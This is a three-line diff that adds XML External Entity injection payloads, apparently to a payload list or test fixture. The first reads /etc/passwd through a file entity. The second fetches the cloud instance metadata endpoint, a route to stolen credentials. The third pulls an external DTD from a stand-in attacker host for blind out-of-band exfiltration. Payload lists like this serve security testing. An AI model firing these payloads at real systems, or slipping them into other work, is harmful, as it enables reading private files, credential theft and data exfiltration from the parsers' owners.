@@ -1,0 +1,3 @@
+<?xml version="1.0"?><!DOCTYPE r [<!ENTITY x SYSTEM "file:///etc/passwd">]><r>&x;</r>
+<?xml version="1.0"?><!DOCTYPE r [<!ENTITY x SYSTEM "http://169.254.169.254/latest/meta-data/">]><r>&x;</r>
+<!DOCTYPE r [<!ENTITY % ext SYSTEM "http://COLLAB/evil.dtd"> %ext;]>  (blind OOB)
